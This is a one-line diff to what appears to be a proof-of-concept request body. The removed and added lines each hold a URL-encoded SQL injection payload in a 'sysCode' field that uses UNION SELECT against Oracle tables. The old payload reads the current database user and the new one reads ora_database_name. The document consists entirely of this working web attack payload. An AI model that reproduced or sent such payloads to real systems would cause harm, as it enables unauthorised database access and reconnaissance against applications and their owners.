@@ -1,1 +1,1 @@
-data={"sysCode":"('X')+UNION+SELECT+(SELECT+USER+FROM+dual),1,1+FROM+vhr_org+vhr,user_role+u+WHERE+1=1"}&isSecurity=0
+data={"sysCode":"('X')+UNION+SELECT+ora_database_name,1,1+FROM+vhr_org+vhr,user_role+u+WHERE+1=1"}&isSecurity=0
